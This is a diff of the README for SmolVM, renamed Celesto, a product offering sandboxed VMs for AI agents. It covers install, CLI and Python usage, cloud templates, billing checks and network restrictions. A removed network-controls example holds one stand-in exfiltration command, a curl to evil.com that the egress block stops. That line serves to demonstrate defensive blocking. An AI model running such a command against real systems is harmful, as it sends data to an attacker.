@@ -1,422 +1,496 @@
 <div align="center">
 
-# SmolVM
+# Celesto
 
-#### Secure, isolated computers that AI agents can use to browse, run code, and get real work done. 
+### Sandboxes for coding agents, CI runners, and RL training
 
-
-<img src="https://ik.imagekit.io/gradsflow/celestoai/logo/celesto%20cover%20low_vFigbRaJI.png">
-
-[![CodeQL](https://github.com/CelestoAI/SmolVM/actions/workflows/github-code-scanning/codeql/badge.svg)](https://github.com/CelestoAI/SmolVM/actions/workflows/github-code-scanning/codeql)
-[![Run Tests](https://github.com/CelestoAI/SmolVM/actions/workflows/pytest.yml/badge.svg)](https://github.com/CelestoAI/SmolVM/actions/workflows/pytest.yml)
+[![CodeQL](https://github.com/CelestoAI/celesto/actions/workflows/github-code-scanning/codeql/badge.svg)](https://github.com/CelestoAI/celesto/actions/workflows/github-code-scanning/codeql)
+[![Run Tests](https://github.com/CelestoAI/celesto/actions/workflows/pytest.yml/badge.svg)](https://github.com/CelestoAI/celesto/actions/workflows/pytest.yml)
 [![License](https://img.shields.io/badge/License-Apache_2.0-orange.svg)](https://opensource.org/licenses/Apache-2.0)
 [![Python 3.11+](https://img.shields.io/badge/python-3.11+-orange.svg)](https://www.python.org/downloads/)
 
-[Quick start](#quickstart) • [Examples](#examples) • [Features](https://docs.celesto.ai/smolvm/features) • [Performance](#performance) • [Docs](https://docs.celesto.ai) • [Discord](https://discord.gg/KNb5UkrAmm) 
+[Quickstart](#quickstart) · [Python API](#use-the-python-api) · [Agents and automation](#agents-and-automation) · [Runtimes](#choose-a-runtime) · [Examples](#examples) · [Docs](https://docs.celesto.ai) · [Discord](https://discord.gg/KNb5UkrAmm)
 
 </div>
 
 ---
 
-SmolVM gives AI agents their own disposable computer. 
-Each microVM boots in milliseconds, runs any code or software you throw at it, persists files and state across sessions, and disappears when you're done — ready to handle thousands of sandboxes in production.
+Celesto gives an AI agent its own computer for running code, browsing the web, and using desktop apps. You can run that computer on your machine during development or in Celesto Cloud for remote and production work.
 
-<br>
+Each computer is a lightweight virtual machine, starts in about 500 ms, and can keep files and state between sessions. Because the agent runs in a separate computer instead of a process on your machine, Celesto provides a stronger boundary for untrusted code.
 
-<table>
-<tr>
-<td width="50%" valign="top">
-<p><img src="https://api.iconify.design/lucide/zap.svg?color=%236e7681" width="24" height="24" align="absmiddle" alt=""> <strong>Sub-second boot</strong></p>
-<p>Your agent has a running VM before the API call returns (~500&nbsp;ms). No waiting for provisioning or image pulls.</p>
-<p><a href="#performance">Read more →</a></p>
-</td>
-<td width="50%" valign="top">
-<p><img src="https://api.iconify.design/lucide/shield.svg?color=%236e7681" width="24" height="24" align="absmiddle" alt=""> <strong>Hardware isolation</strong></p>
-<p>Each sandbox runs in its own virtual machine with hardware-level separation. Untrusted code can't escape or access your host.</p>
-<p><a href="#security">Read more →</a></p>
-</td>
-</tr>
-<tr>
-<td width="50%" valign="top">
-<p><img src="https://api.iconify.design/lucide/network.svg?color=%236e7681" width="24" height="24" align="absmiddle" alt=""> <strong>Network controls</strong></p>
-<p>Lock down egress to specific domains so agents can't call home or exfiltrate data.</p>
-<p><a href="#network-controls">Read more →</a></p>
-</td>
-<td width="50%" valign="top">
-<p><img src="https://api.iconify.design/lucide/monitor.svg?color=%236e7681" width="24" height="24" align="absmiddle" alt=""> <strong>Browser sandbox</strong></p>
-<p>Give agents a full browser inside the sandbox. Navigate, click, fill forms, and watch it live in your own browser.</p>
-<p><a href="#browser-sandbox">Read more →</a></p>
-</td>
-</tr>
-<tr>
-<td width="50%" valign="top">
-<p><img src="https://api.iconify.design/lucide/folder.svg?color=%236e7681" width="24" height="24" align="absmiddle" alt=""> <strong>File sharing</strong></p>
-<p>Share local directories with the sandbox, read-only or writable. Agents work on your real codebase without copying files around.</p>
-<p><a href="#mount-host-directories">Read more →</a></p>
-</td>
-<td width="50%" valign="top">
-<p><img src="https://api.iconify.design/lucide/camera.svg?color=%236e7681" width="24" height="24" align="absmiddle" alt=""> <strong>Snapshots</strong></p>
-<p>Pause a sandbox and resume it later with everything intact — memory, disk, and running processes.</p>
-<p><a href="https://docs.celesto.ai/smolvm/features/snapshots">Read more →</a></p>
-</td>
-</tr>
-<tr>
-<td width="50%" valign="top">
-<p><img src="https://api.iconify.design/lucide/bot.svg?color=%236e7681" width="24" height="24" align="absmiddle" alt=""> <strong>Coding agents</strong></p>
-<p>One command to launch a sandbox with Claude Code, Codex, or Pi pre-installed and git credentials forwarded.</p>
-<p><a href="#coding-agents">Read more →</a></p>
-</td>
-<td width="50%" valign="top">
-<p><img src="docs/assets/icons/windows.svg" width="24" height="24" align="absmiddle" alt=""> <strong>Windows sandbox</strong></p>
-<p>Boot a Windows 11 guest and drive it from Python — PowerShell, file upload, env vars. Linux host only for now.</p>
-<p><a href="#windows-sandbox">Read more →</a></p>
-</td>
-</tr>
-</table>
-
-
-## Use cases
-
-- **Run untrusted code safely.** Execute AI-generated code in an isolated sandbox instead of on your machine.
-- **Give agents a browser.** Spin up a full browser sandbox that agents can see and control in real time.
-- **Let agents read your project.** Mount a local directory so agents can explore your codebase inside a sandbox.
-- **Keep state across turns.** Reuse the same sandbox throughout a multi-step workflow.
-
+These docs use one word for each idea. See the [glossary](GLOSSARY.md) for what "computer", "desktop", and "browser session" mean, or browse the [documentation index](docs/README.md) for guides.
 
 ## Quickstart
 
-Install SmolVM with a single command:
+### 1. Install Celesto
+
+On Linux or macOS, this command installs the Celesto CLI and Python SDK, prepares the machine, and checks that it is ready:
 
 ```bash
-curl -sSL https://celesto.ai/install.sh | bash
+curl -fsSL https://celesto.ai/install.sh | bash
 ```
-
-This installs everything you need (including Python), configures your machine, and verifies the setup.
 
 <details>
-<summary>Manual installation</summary>
+<summary>Manual local setup</summary>
+
+Install Celesto with Python 3.11 or newer, prepare the machine, then check the setup:
 
 ```bash
-pip install smolvm
-smolvm setup
-smolvm doctor
+pip install celesto
+celesto setup
+celesto doctor
 ```
 
-On supported Linux and macOS systems, `pip install smolvm` also pulls in the matching `smolvm-core` wheel automatically. Most users do not need Rust installed.
-
-Linux may prompt for `sudo` during setup so it can install host dependencies and configure runtime permissions.
-
-For golden-AMI builds, two-stage deploys, pinning the Firecracker version, and other non-default install paths, see [docs/installation.md](docs/installation.md).
+On macOS, setup uses Homebrew to install [QEMU](https://www.qemu.org/docs/master/system/i386/microvm.html). On Linux, setup may ask for `sudo`.
 
 </details>
 
-### Start a sandbox in Python
+### 2. Create a computer
+
+Give the computer a name so later commands can find it:
+
+```bash
+celesto computer create --name my-computer
+```
+
+`celesto sandbox` remains an equivalent spelling for every `celesto computer` subcommand. See [older names you will still see](GLOSSARY.md#older-names-you-will-still-see).
+
+### 3. Run a command
+
+Everything after `--` runs inside the computer:
+
+```bash
+celesto computer exec my-computer -- python --version
+```
+
+### 4. Delete the computer
+
+Delete it when you no longer need its files or state:
+
+```bash
+celesto computer delete my-computer
+```
+
+Use `celesto computer stop my-computer` instead when you want to keep it for later. Restart it with `celesto computer start my-computer`.
+
+Local CLI and Python SDK usage telemetry displays a notice before sending limited
+installation and feature counts. PostHog may infer approximate location from the
+request IP address. To turn telemetry off, run `celesto config telemetry off`
+or set `CELESTO_NO_TELEMETRY=1` in your environment. See the
+[CLI reference](docs/reference/cli.md#local-usage-telemetry) and
+[privacy policy](https://celesto.ai/legal/privacy-policy).
+
+## Use the Python API
+
+The installer includes the Python SDK. The `with` block creates a local computer when the block starts and deletes it when the block ends:
 
 ```python
-from smolvm import SmolVM
+from celesto import Computer
 
-vm = SmolVM()
-result = vm.run("echo 'Hello from the sandbox!'")
-print(result)
-vm.stop()
+with Computer() as computer:
+    result = computer.run("echo 'Hello from Celesto!'")
+    print(result.stdout)
 ```
 
-### Start a sandbox from the CLI
+### Run in Celesto Cloud
 
-Create a sandbox, check that it's running, then stop it:
+Cloud computers do not require virtualization software on your machine. First, set your API key:
 
 ```bash
-smolvm sandbox create --name my-sandbox
-# my-sandbox  running  172.16.0.2
-
-smolvm sandbox list
-# NAME         STATUS   IP
-# my-sandbox   running  172.16.0.2
-
-smolvm sandbox stop my-sandbox
+export CELESTO_API_KEY="your-api-key"
 ```
 
-Open a shell inside a running sandbox:
-
-```bash
-smolvm sandbox shell my-sandbox
-```
-
-Use `smolvm sandbox ssh my-sandbox` when you specifically need an SSH session.
-
-Run a single command in a running sandbox without opening a shell — useful in scripts. Put the command after `--`, and add `--start` if you want a stopped sandbox started first:
-
-```bash
-smolvm sandbox exec my-sandbox -- python --version
-```
-
-If something goes wrong, read the sandbox's logs (add `--follow` to watch them live):
-
-```bash
-smolvm sandbox logs my-sandbox
-```
-
-Tip: turn on tab completion so your shell can finish commands and sandbox names for you — run `smolvm completion bash --install` (or `zsh`, `fish`) once. See the [CLI reference](docs/reference/cli.md#shell-completion) for details.
-
-## macOS desktop sandbox (preview)
-
-On an Apple Silicon Mac, SmolVM can open a temporary macOS desktop for testing apps and installers without changing your everyday system. The first run downloads macOS from Apple and prepares a reusable local image.
-
-```bash
-smolvm setup --macos
-```
-
-Create the desktop sandbox:
-
-```bash
-smolvm sandbox create --os macos --name test-mac
-# Next: smolvm sandbox desktop test-mac
-```
-
-Open it in the built-in Screen Sharing app:
-
-```bash
-smolvm sandbox desktop test-mac
-```
-
-Image preparation needs about 50 GB and 20–40 minutes. macOS images stay on the Mac that created them, and at most two macOS guests can run at once. See the [macOS desktop guide](docs/guides/macos.md) for shared folders, limits, and cleanup.
-
-## Windows sandbox
-
-SmolVM can boot a Windows 11 guest as well as Linux. Hand it a Windows image and you get the same Python and CLI you use for Linux — run PowerShell, upload files, set environment variables, and run many sandboxes in parallel from one baseline image.
+Then run the same Python code with the cloud provider:
 
 ```python
-from smolvm import SmolVM
+from celesto import Computer
 
-with SmolVM(
-    os="windows",
-    image="~/.smolvm/images/win11.qcow2",
-    ssh_user="smolvm",
-    ssh_password="smolvm",
-) as vm:
-    print(vm.run("Write-Output 'hello from windows'").stdout)
+with Computer(provider="cloud") as computer:
+    result = computer.run("echo 'Hello from Celesto Cloud!'")
+    print(result.stdout)
 ```
 
-Build your own image from a Windows ISO:
+| Provider | Best for | What your machine needs |
+| --- | --- | --- |
+| Local | Development, tests, and private workloads on your machine | Local virtualization setup |
+| Cloud | Remote tasks, persistent workspaces, and production workloads | Python package and `CELESTO_API_KEY` |
 
-```bash
-smolvm windows build-image --iso ./Win11.iso \
-    --virtio-win-iso ./virtio-win.iso \
-    --output ~/.smolvm/images/win11.qcow2
-```
+### Start cloud computers with your packages installed
 
-Windows guests need a Linux host with KVM. Host mounts, network controls, and snapshots are Linux-only today. See the full [Windows guide](https://docs.celesto.ai/smolvm/guides/windows-guests) for details.
-
-
-## Coding agents
-
-It sucks to “press enter and accept changes” every few seconds while using coding agents. SmolVM makes it easy to isolate the agent coding environment from the host (laptops).
-
-With a single command you get a claude/codex pre-installed sandbox ready with git credential to make you build a billion dollar business without making any mistake ;)
-
-Video tutorial:
-
-<a href="https://youtu.be/j1qyrTsI0Jw"><img src="https://img.youtube.com/vi/j1qyrTsI0Jw/maxresdefault.jpg" alt="Coding agents in a sandbox" width="480"></a>
-
-```bash
-smolvm codex start  # start a new environment with codex preinstalled
-
-smolvm claude start  # start a new environment with claude preinstalled
-
-smolvm pi start  # start a new environment with the Pi coding agent preinstalled
-```
-
-
-## Browser sandbox
-
-SmolVM can also start a full browser inside a sandbox. This is useful when agents need to navigate websites, fill out forms, take screenshots, or connect through VNC.
-
-Start a visible browser sandbox from Python:
+A custom template is a built-in template plus your own setup commands. Celesto runs the commands once and saves the result, so every cloud computer you create from the template starts with your packages ready:
 
 ```python
-from smolvm import SmolVM
+from celesto import Template
 
-with SmolVM.browser(headless=False) as browser:
-    print(browser.cdp_url)  # Automation endpoint for Playwright or CDP tools
-    print(browser.viewer_url)  # Web URL you can open to watch live
-    print(browser.display_url)  # VNC URL for clients or computer-use agents
-```
-
-Use `browser.cdp_url` when a browser automation tool needs a Chromium DevTools
-connection address. Use `browser.viewer_url` when you want to watch the session
-in your own browser. Use `browser.display_url` when a VNC client or
-computer-use agent needs to control the screen.
-
-Start the same browser sandbox from the CLI:
-
-```bash
-smolvm browser start --live
-# Sandbox: browser-a1b2c3d4
-# Viewer URL: http://127.0.0.1:36080/vnc.html?autoconnect=1&resize=scale  # open in a browser
-# Display URL: vnc://127.0.0.1:35900                                      # give to a VNC client or agent
-```
-
-Use `SmolVM.browser(headless=True)` for browser automation only; it gives you
-`cdp_url` and no visible viewer. Use `SmolVM.browser(headless=False)` for a
-visible browser; it gives you `cdp_url`, `viewer_url`, and `display_url`. Use
-`SmolVM.desktop()` for a full desktop display; it gives you `viewer_url` and
-`display_url`, and may not provide a browser automation endpoint.
-
-Open the viewer URL to watch the browser in real time, or give the display URL to a computer-use agent or VNC client. When you're done, list and stop sandboxes:
-
-```bash
-smolvm browser list
-smolvm browser stop sess_a1b2c3
-```
-
-See [examples/browser_sandbox.py](examples/browser_sandbox.py) for a complete Python example.
-
-
-## Network controls
-
-By default, sandboxes have full internet access. You can restrict which domains a sandbox can reach by passing `internet_settings`:
-
-```python
-from smolvm import SmolVM
-
-vm = SmolVM(
-    internet_settings={
-        "allowed_domains": ["https://api.openai.com"],
-    }
+template = Template.create(
+    name="data-env",
+    build_script="apt-get install -y ffmpeg\npip install pandas",
 )
+template.wait(on_log=print)  # prints the build log; returns when the build is ready
 
-vm.run("curl https://api.openai.com/v1/models")  # allowed
-vm.run("curl https://evil.com/exfiltrate")  # blocked
+with template.create_computer() as computer:
+    print(computer.run("ffmpeg -version").stdout)
 ```
 
-See [docs/guides/networking.md](docs/guides/networking.md) for how it works under the hood.
+The build script runs once, as root, and stops at the first failing command. Files can't be uploaded with it, so list packages directly instead of using `pip install -r requirements.txt`. Check a script first with `Template.lint(script)`, load a template with `Template.get("tpl_...")`, or pass its ID as `CloudComputer(template_id="tpl_...")`. See the [custom templates guide](https://docs.celesto.ai/cloud/features/custom-templates) for limits, errors, and rebuilding.
 
+## Agents and automation
 
-## Mount host directories
+Celesto commands print readable output by default. Add `--json` when a script or agent needs stable, machine-readable output. Every JSON response contains `ok`, `command`, `exit_code`, `data`, and `error` fields.
 
-You can give a sandbox access to a folder on your machine. This is useful when an agent needs to work with an existing project without copying files back and forth.
+Check the machine before accepting work. `--strict` makes warnings fail the check:
 
 ```bash
-smolvm sandbox create --name my-sandbox --mount ~/Projects/my-app
-smolvm sandbox shell my-sandbox
-ls /workspace   # your host files appear here
+celesto doctor --strict --json
 ```
 
-By default the host folder is read-only — the sandbox can read every file, but changes stay inside the sandbox and never touch the originals. If the agent creates or edits files under `/workspace`, those changes live only in the VM's overlay layer.
-
-Mount at a custom path, or mount multiple directories:
+Create a named computer and capture the JSON response:
 
 ```bash
-smolvm sandbox create --mount ~/Projects/my-app:/code --mount ~/data:/mnt/data
+celesto computer create --name agent-job --json
 ```
 
-When you do want the sandbox to edit your host files, add `--writable-mounts`:
+Run a command without opening an interactive shell:
 
 ```bash
-smolvm sandbox create --mount ~/Projects/my-app --writable-mounts
+celesto computer exec agent-job --json -- python -m pytest
 ```
 
-Every directory passed with `--mount` becomes writable; writes from the guest are visible on the host immediately. The flag applies to all mounts on that command, so don't pair a folder you want the sandbox to modify with one you want kept untouched.
+Always clean up the computer by its exact name when the job ends:
 
-The same works from Python:
+```bash
+celesto computer delete agent-job --json
+```
+
+Use unique names for concurrent jobs. Prefer `exec` for automation; reserve `shell`, `ssh`, and `desktop` for interactive work. Commands return a nonzero exit code on failure, and JSON errors include a recovery command when Celesto can provide one.
+
+## Can your balance cover the next CI run?
+
+Running out of credit can interrupt jobs and delay a release. You can now check
+your balance, runner prices and automatic top-ups from the terminal before you
+start a batch. Use the numbers to decide whether to run everything now, split
+the batch or add credit first.
+
+For example, **40 Large jobs running for 30 minutes each cost $1.60** at
+$0.08 per runner-hour. With $2 in prepaid credit, that leaves $0.40 for retries
+and other work. A balance check includes recorded usage, but it reserves no
+credit. Allow for the time left on jobs already running.
+
+Runner prices are public. For workspace checks, sign in with `celesto auth login`
+or set `CELESTO_API_KEY` to your workspace's default key. It has permissions
+beyond billing, so keep it out of pull request jobs.
+
+```bash
+celesto billing rates
+celesto billing balance
+celesto billing auto-topup
+```
+
+If you rely on automatic top-ups, check whether they're enabled, paused or at
+the monthly limit. That limit covers automatic purchases only. Manual purchases
+can take total spending above it.
+
+To estimate a batch in your own release process, add
+[`--json` to any billing command](docs/reference/cli.md#check-cloud-billing)
+or use Python to calculate the cost at the current rate.
 
 ```python
-from smolvm import SmolVM
+from celesto import Billing
 
-with SmolVM(mounts=["~/Projects/my-app"], writable_mounts=True) as vm:
-    vm.run("echo hello > /workspace/from-sandbox.txt")
+jobs = 40
+minutes_per_job = 30
+rates = {rate.id: rate.hourly_rate_usd for rate in Billing.rates()}
+estimate = rates["large"] * jobs * minutes_per_job / 60
+print(f"Estimated batch cost: ${estimate:.2f}")
+
+balance = Billing.balance()
+if balance.available and balance.prepaid_credit_remaining_usd is not None:
+    print(f"Prepaid credit: ${balance.prepaid_credit_remaining_usd}")
+else:
+    print("Prepaid balance unavailable. Check Billing before starting.")
+
+topup = Billing.auto_topup()
+print("Auto top-up enabled:", topup.enabled)
+if topup.paused_reason:
+    print("Paused:", topup.paused_reason)
+print("Monthly limit reached:", topup.monthly_limit_reached)
 ```
 
-## Upload a file
+## Run Pi in Celesto Cloud
 
-You can copy one file into a running sandbox without mounting a whole folder.
-This is useful when an agent needs a config file, script, or small input file.
+Run Pi's coding tools in a Celesto computer while keeping its interface and model authentication local:
 
 ```bash
-# Copy a file from your machine into the sandbox.
-smolvm sandbox file upload my-sandbox ./prompt.txt /tmp/prompt.txt
-
-# Open a shell in the sandbox to confirm the file is there.
-smolvm sandbox shell my-sandbox
-# Then, inside the sandbox shell:
-cat /tmp/prompt.txt
+pi install npm:@celestoai/pi
+celesto auth login
+pi --celesto
 ```
 
-For a temporary, one-shot sandbox, the same works from Python. The sandbox
-and uploaded file are deleted when the context exits:
+Use `/celesto push` inside Pi to copy the project explicitly. See the [Pi extension guide](pi/README.md) for workspace synchronization, reuse, and cleanup.
+
+## Inspect and connect
+
+Use `celesto computer list` to see computers, `celesto computer logs my-computer` to inspect startup output, or `celesto computer shell my-computer` to open a fast interactive shell.
+
+Add `--follow` to stream logs. Use `celesto computer ssh my-computer` when you need an SSH session. See the [CLI reference](docs/reference/cli.md) for every command and shell completion.
+
+## Choose a runtime
+
+Celesto exposes one default API and focused APIs for browser and desktop work:
+
+| Runtime | Use it when an agent needs | Python API | CLI |
+| --- | --- | --- | --- |
+| Minimal computer | Commands, code, and files | `Computer()` | `celesto computer` |
+| Browser session | Chromium, CDP, screenshots, or a live viewer | `Celesto.browser()` | `celesto browser` |
+| Computer with a desktop | A full desktop and multiple GUI apps | `Celesto.computer()` | `celesto computer create --desktop` |
+| Windows computer | PowerShell or Windows software | `Celesto(os="windows", ...)` | `celesto computer create --os windows --image PATH` |
+| macOS desktop | App or installer tests on Apple Silicon | — | `celesto computer create --os macos` |
+
+Use `Computer` for the common minimal computer path. Use the `Celesto` factories for focused browser and desktop runtimes. Use `Celesto(...)` directly when you need low-level options such as the backend, communication channel, operating system, shared folders, or network policy.
+
+## Core capabilities
+
+| Capability | What it provides |
+| --- | --- |
+| Fast start | A ready computer in about 500 ms, without an image pull on each start |
+| Isolation | Each computer is separate from your machine and from other computers |
+| Local or cloud | The same `Computer` API across development and production |
+| Persistent state | Files and state that survive across sessions |
+| Shared folders | Read-only or writable access to selected folders on your machine |
+| Snapshots | Pause and restore memory, disk, and active processes |
+| Network policy | Disable outbound access or allow specific IPv4 ranges on Linux with Firecracker |
+| Multiple operating systems | Linux, Windows 11, and macOS preview support |
+
+## Browser
+
+Use a browser session when an agent only needs Chromium. Celesto exposes a CDP endpoint for automation and, in visible mode, URLs for live view and screen control.
 
 ```python
-from smolvm import SmolVM
+from celesto import Celesto
 
-with SmolVM() as vm:
-    vm.upload_file("./prompt.txt", "/tmp/prompt.txt")
+with Celesto.browser(headless=False) as browser:
+    print(browser.cdp_url)
+    print(browser.viewer_url)
 ```
 
-The destination must be an absolute path inside the sandbox (starting
-with `/`), and any existing file at that path is overwritten.
+- `cdp_url`: connect Playwright or another CDP client.
+- `viewer_url`: watch the browser from another browser.
+- `display_url`: unavailable for raw VNC; use the authenticated browser viewer.
 
+Use `headless=True` when the agent only needs CDP. Start a visible browser from the CLI with:
+
+```bash
+celesto browser start --live
+```
+
+See [examples/browser_sandbox.py](examples/browser_sandbox.py) for a complete example.
+
+## Computer with a desktop
+
+Use a computer with a desktop when an agent needs to see and use more than a browser. The default image includes Chromium, a terminal, a file manager, and a text editor.
+
+```python
+from celesto import Celesto
+
+with Celesto.computer() as computer:
+    print(computer.display.viewer_url)
+    print(computer.browser.cdp_url)
+
+    computer.files.write("/workspace/task.txt", "Review this file")
+    print(computer.run("ls -la /workspace").stdout)
+```
+
+The API groups screen access under `computer.display` and Chromium access under `computer.browser`. If Chromium closes while the desktop stays active, call `computer.browser.launch()`.
+
+The first start downloads and verifies the Linux desktop image. Later starts reuse the cached image, so Docker is not required.
+
+```bash
+celesto computer create --desktop --name assistant
+celesto computer open assistant
+celesto computer delete assistant --desktop
+```
+
+See the [desktop guide](docs/guides/computers.md) for Python and TypeScript examples.
+
+## Windows computer
+
+Use a Windows computer when an agent must run PowerShell or Windows software. Celesto can boot Windows 11 from a baseline image, upload files, set environment variables, and start multiple computers from the same image.
+
+```python
+from celesto import Celesto
+
+with Celesto(
+    os="windows",
+    image="~/.celesto/images/win11.qcow2",
+    ssh_user="celesto",
+    ssh_password="celesto",
+) as computer:
+    print(computer.run("Write-Output 'hello from windows'").stdout)
+```
+
+Create an image from a Windows ISO:
+
+```bash
+celesto windows build-image \
+    --iso ./Win11.iso \
+    --virtio-win-iso ./virtio-win.iso \
+    --output ~/.celesto/images/win11.qcow2
+```
+
+Windows computers need a Linux machine with KVM. Shared folders, network controls, and snapshots work only on Linux computers. See the [Windows guide](docs/guides/windows.md) for image setup and requirements.
+
+## macOS desktop preview
+
+On an Apple Silicon Mac, Celesto can create a temporary macOS desktop for app and installer tests without changes to your main system.
+
+Prepare the reusable local image:
+
+```bash
+celesto setup --macos
+```
+
+Create and open a desktop:
+
+```bash
+celesto computer create --os macos --name test-mac
+celesto computer desktop test-mac
+```
+
+The first setup downloads macOS from Apple, requires about 50 GB, and takes 20–40 minutes. The image stays on the Mac that created it. Celesto supports at most two macOS computers at once. See the [macOS desktop guide](docs/guides/macos.md) for limits, shared folders, and cleanup.
+
+## Common workflows
+
+### Share a folder from your machine
+
+Give a local computer access to an existing project without a copy step:
+
+```bash
+celesto computer create --name my-computer --mount ~/Projects/my-app
+celesto computer shell my-computer
+ls /workspace
+```
+
+Shared folders are read-only by default. The computer can read the source files, but writes under `/workspace` stay inside the computer and do not change the copy on your machine.
+
+Choose a path inside the computer, or share multiple folders:
+
+```bash
+celesto computer create \
+    --mount ~/Projects/my-app:/code \
+    --mount ~/data:/mnt/data
+```
+
+Add `--writable-mounts` only when the computer must change the files on your machine:
+
+```bash
+celesto computer create \
+    --mount ~/Projects/my-app \
+    --writable-mounts
+```
+
+The flag applies to every shared folder in that command. Do not combine a writable project folder with a folder that must remain unchanged.
+
+The same option exists in Python:
+
+```python
+from celesto import Celesto
+
+with Celesto(mounts=["~/Projects/my-app"], writable_mounts=True) as computer:
+    computer.run("echo hello > /workspace/from-computer.txt")
+```
+
+### Upload one file
+
+Copy a config, script, or small input into a running computer:
+
+```bash
+celesto computer file upload my-computer ./prompt.txt /tmp/prompt.txt
+```
+
+Or upload a file to a temporary computer from Python:
+
+```python
+from celesto import Celesto
+
+with Celesto() as computer:
+    computer.upload_file("./prompt.txt", "/tmp/prompt.txt")
+```
+
+The destination must be an absolute path inside the computer. Celesto replaces any file that already exists at that path.
+
+### Restrict network access
+
+Computers have internet access by default. On Linux with Firecracker, use `vsock` to keep command and file-transfer access while you disable outbound network access:
+
+```python
+from celesto import Celesto
+
+with Celesto(
+    backend="firecracker",
+    comm_channel="vsock",
+    internet_settings={"mode": "off"},
+) as computer:
+    print(computer.run("echo hello").stdout)
+```
+
+Use `mode="restricted"` with `allowed_cidrs` to allow specific IPv4 addresses or ranges. The restricted modes require private network mode and do not support shared folders or exposed ports. Explicit command output and file downloads still work when outbound access is off.
+
+An `allowed_domains` list resolves domains during setup and permits the resulting IP addresses. It does not check the hostname on each connection. DNS servers do not receive automatic access. See the [network guide](docs/guides/networking.md) for supported combinations.
 
 ## Examples
 
-### Getting started
+### Start here
 
-| What you'll learn | Example |
+| Goal | Example |
 | --- | --- |
-| Run code in a sandbox | [quickstart_sandbox.py](examples/quickstart_sandbox.py) |
-| Start a browser sandbox | [browser_sandbox.py](examples/browser_sandbox.py) |
-| Pass environment variables into a sandbox | [env_injection.py](examples/env_injection.py) |
+| Run code in a computer | [quickstart_sandbox.py](examples/quickstart_sandbox.py) |
+| Start a browser session | [browser_sandbox.py](examples/browser_sandbox.py) |
+| Pass environment variables | [env_injection.py](examples/env_injection.py) |
 
 ### Agent framework integrations
 
-These examples show how to wrap SmolVM as a tool for popular agent frameworks, so an AI model can run shell commands or drive a browser through your sandbox.
-
-| Framework | Example |
+| Framework or task | Example |
 | --- | --- |
 | OpenAI Agents | [openai_agents_tool.py](examples/agent_tools/openai_agents_tool.py) |
 | LangChain | [langchain_tool.py](examples/agent_tools/langchain_tool.py) |
-| PydanticAI — shell tool | [pydanticai_tool.py](examples/agent_tools/pydanticai_tool.py) |
-| PydanticAI — reusable sandbox across turns | [pydanticai_reusable_tool.py](examples/agent_tools/pydanticai_reusable_tool.py) |
-| PydanticAI — browser automation | [pydanticai_agent_browser.py](examples/agent_tools/pydanticai_agent_browser.py) |
-| Computer use (click and type) | [computer_use_browser.py](examples/agent_tools/computer_use_browser.py) |
+| PydanticAI shell tool | [pydanticai_tool.py](examples/agent_tools/pydanticai_tool.py) |
+| PydanticAI computer across turns | [pydanticai_reusable_tool.py](examples/agent_tools/pydanticai_reusable_tool.py) |
+| PydanticAI browser automation | [pydanticai_agent_browser.py](examples/agent_tools/pydanticai_agent_browser.py) |
+| Computer use | [computer_use_browser.py](examples/agent_tools/computer_use_browser.py) |
 
-### Advanced
-
-| What it does | Example |
-| --- | --- |
-| Install and run OpenClaw inside a Debian sandbox with a 4 GB root filesystem | [openclaw.py](examples/openclaw.py) |
-
-Each script shows its own `pip install ...` line when it needs extra packages.
-
+Each example includes any extra package command it requires.
 
 ## Security
 
-SmolVM automatically trusts new sandboxes on first connection to keep setup simple. This is safe for local development, but you should not expose sandbox network ports publicly without extra controls. See [SECURITY.md](SECURITY.md) for the full policy and scope.
+Each computer runs in its own virtual machine, which provides a stronger isolation boundary than process-level containers. Isolation still depends on secure configuration of your machine, the hypervisor, images, credentials, shared folders, and networking.
 
+Celesto verifies a computer's SSH identity before sending credentials. Updated managed Linux images supply their public key through the local boot console; other images require a trusted known-hosts file. Do not expose computer ports to the public internet without authentication and network controls. Treat writable shared folders, forwarded credentials, and services the computer can reach on your machine as explicit trust decisions.
+
+See [secure local access](docs/security.md) for dashboard tokens, private browser links, SSH setup, and upgrade requirements. See [SECURITY.md](SECURITY.md) for the security policy and disclosure process.
 
 ## Performance
 
-SmolVM ships a benchmark suite that measures the timings AI agents actually feel: cold start, time-to-interactive, pause/resume, and snapshot create/restore. It drives the public Python SDK on whichever backend is native to your host — Firecracker on Linux, QEMU on macOS.
-
-Run it locally:
+The benchmark suite measures cold start, time to interactive, pause and resume, and snapshot create and restore. It uses the public Python SDK with the native backend for your machine: Firecracker on Linux and QEMU on macOS.
 
 ```bash
 uv run python scripts/benchmarks/bench.py
 ```
 
-See [scripts/benchmarks/README.md](scripts/benchmarks/README.md) for flags, output format, and what each metric means.
-
-
+See the [benchmark guide](scripts/benchmarks/README.md) for flags, output, and metric definitions.
 
 ## Contributing
 
-See [CONTRIBUTING.md](CONTRIBUTING.md) to get started.
-
+See [CONTRIBUTING.md](CONTRIBUTING.md) to set up a development environment and submit a change. Coding agents should also read [AGENTS.md](AGENTS.md) for repository guidance.
 
 ## License
 
-Apache 2.0 — see [LICENSE](LICENSE) for details.
+Apache 2.0. See [LICENSE](LICENSE) for details.
 
 ---
+
 <div align="center">
-Built with 🧡 in London by <a href="https://celesto.ai">Celesto AI</a>
+
+Built with 🧡 by [Celesto AI](https://celesto.ai)
+
 </div>
